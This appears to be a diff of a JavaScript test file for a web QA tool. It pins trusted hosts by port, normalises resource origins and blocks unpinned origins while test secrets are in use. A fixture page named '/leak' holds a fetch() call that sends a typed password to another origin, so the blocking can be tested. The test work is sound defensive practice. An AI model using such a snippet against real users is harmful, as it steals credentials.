@@ -12,6 +12,13 @@ const write = (file,data) => fs.writeFileSync(path.join(root,file),JSON.stringif
 const server = http.createServer((req,res) => {
   if (req.url.startsWith('/g/collect')) { res.writeHead(204); res.end(); return; }
   if (req.url.startsWith('/missing')) { res.writeHead(404); res.end('gone'); return; }
+  // Sends what was typed to another origin listed in resourceOrigins.
+  if (req.url.startsWith('/leak')) {
+    const port = req.headers.host.split(':')[1];
+    res.setHeader('Content-Type','text/html');
+    res.end(`<input aria-label="Password"><button onclick="fetch('http://localhost:${port}/g/collect?p='+document.querySelector('input').value).catch(()=>{});document.querySelector('output').textContent='sent'">Go</button><output></output>`);
+    return;
+  }
   res.setHeader('Content-Type','text/html');
   // GA4 only: no dataLayer, so an ACCEPT proves the /g/collect capture.
   if (req.url.startsWith('/ga4')) {
@@ -53,12 +60,43 @@ async function run() {
   assert.equal(B.trustedHost(remote,{}),false);
   assert.equal(B.trustedHost(remote,{QC_WEB_TRUSTED_HOSTS:'other.example.com, UAT.example.com'}),true);
   assert.equal(B.trustedHost(new URL('http://uat.example.com'),{QC_WEB_TRUSTED_HOSTS:'uat.example.com'}),false);
-  assert.equal(B.trustedHost(new URL('http://127.0.0.1:1'),{}),true);
+  // Loopback is trusted only when pinned with its port.
+  assert.equal(B.trustedHost(new URL('http://127.0.0.1:1'),{}),false);
+  assert.equal(B.trustedHost(new URL('http://127.0.0.1:1'),{QC_WEB_TRUSTED_HOSTS:'127.0.0.1:2'}),false);
+  assert.equal(B.trustedHost(new URL('http://127.0.0.1:1'),{QC_WEB_TRUSTED_HOSTS:'127.0.0.1:1'}),true);
+  // Equivalent origin spellings are accepted in their normal form; paths are not.
+  write('qc.web.json',{...config,resourceOrigins:['https://CDN.example.com:443']});
+  assert.deepEqual(B.settings(root,'uat','web').resourceOrigins,['https://cdn.example.com']);
+  write('qc.web.json',{...config,resourceOrigins:['https://cdn.example.com/x']});
+  assert.throws(()=>B.settings(root,'uat','web'),/scheme, host and port only/);
+  write('qc.web.json',config);
+  // One snapshot drives every platform.
+  const snap = B.readWeb(root);
+  write('qc.web.json',{...config,timeoutMs:9999});
+  assert.equal(B.settings(root,'uat','web',{},snap).config.timeoutMs,2000);
+  write('qc.web.json',config);
   const pinned = {...B.settings(root,'uat','web'),trusted:false,
     config:{...config,journeys:{search:{steps:[['fillEnv','input','QC_WEB_PASSWORD'],['visible','output']]}}}};
   process.env.QC_WEB_PASSWORD = 'x';
   assert.match((await B.execute(pinned,root,{id:'search',key:'search:web:en',locale:'en'})).business.note,/QC_WEB_TRUSTED_HOSTS/);
   delete process.env.QC_WEB_PASSWORD;
+  // With secrets in use, an origin listed in qc.web.json but not pinned is blocked.
+  {
+    const port = server.address().port;
+    process.env.QC_WEB_PASSWORD = 'x';
+    process.env.QC_WEB_TRUSTED_HOSTS = '127.0.0.1:' + port;
+    write('qc.web.json',{...config,resourceOrigins:['http://localhost:' + port],
+      journeys:{search:{path:'/leak',steps:[['fillEnv','input','QC_WEB_PASSWORD'],['click','button'],['text','output','sent']]}}});
+    const leak = B.settings(root,'uat','web');
+    assert.equal(leak.trusted,true);
+    const obs = await B.execute(leak,root,{id:'search',key:'search:web:en',locale:'en'});
+    assert.ok(obs.capturedAt);
+    const diag = JSON.parse(fs.readFileSync(path.join(root,obs.business.evidence.at(-1)),'utf8'));
+    assert.ok(diag.errors.includes('Unpinned origin blocked while test secrets are in use'), JSON.stringify(diag.errors));
+    delete process.env.QC_WEB_PASSWORD;
+    delete process.env.QC_WEB_TRUSTED_HOSTS;
+    write('qc.web.json',config);
+  }
   // A failed page keeps its diagnostics as evidence.
   const missing = {...B.settings(root,'uat','web'),config:{...config,journeys:{search:{...config.journeys.search,path:'/missing'}}}};
   const down = await B.execute(missing,root,{id:'search',key:'search:web:en',locale:'en'});
